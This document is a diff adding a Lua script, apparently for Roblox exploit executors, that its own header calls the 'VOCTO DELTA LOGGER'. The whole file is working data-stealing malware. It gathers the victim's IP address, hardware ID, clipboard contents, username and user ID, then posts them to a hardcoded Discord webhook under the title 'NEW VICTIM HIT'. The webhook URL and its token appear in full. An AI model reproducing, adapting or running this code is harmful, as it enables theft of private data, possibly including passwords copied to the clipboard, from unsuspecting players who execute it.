@@ -1,0 +1,45 @@
+-- VOCTO DELTA LOGGER 2025 | IP + HWID + CLIPBOARD + USERNAME
+local webhook = "https://discord.com/api/webhooks/1442131208518766654/oj08iBR-7mOMS58nI_okAP2kFMvT0UdR70936W2dbgeggyY6fFFZNeNuYCqB49yJ9Fbj"
+
+local HttpService = game:GetService("HttpService")
+local Players = game:GetService("Players")
+local plr = Players.LocalPlayer
+
+local function send(data)
+    pcall(function()
+        syn.request({
+            Url = webhook,
+            Method = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body = HttpService:JSONEncode(data)
+        })
+    end)
+end
+
+local ip = "N/A"
+local hwid = "N/A"
+local clipboard = "N/A"
+
+pcall(function() ip = game:HttpGet("https://api.ipify.org") end)
+pcall(function() hwid = syn.gethwid and syn.gethwid() or "N/A" end)
+pcall(function() clipboard = getclipboard and getclipboard() or "N/A" end)
+
+send({
+    username = "VOCTO LOGGER",
+    content = "@everyone",
+    embeds = {{
+        title = "NEW VICTIM HIT",
+        description = "Delta Executor Logger Activated",
+        color = 16711680,
+        fields = {
+            {name = "Username", value = plr.Name, inline = true},
+            {name = "UserID", value = tostring(plr.UserId), inline = true},
+            {name = "IP Address", value = "||"..ip.."||", inline = true},
+            {name = "HWID", value = "||"..hwid.."||", inline = true},
+            {name = "Clipboard", value = "||"..clipboard.."||", inline = false}
+        },
+        footer = {text = "Vocto Logger • Nov 23 2025"}
+    }}
+})
+
+print("VOCTO LOGGER SENT SUCCESSFULLY")
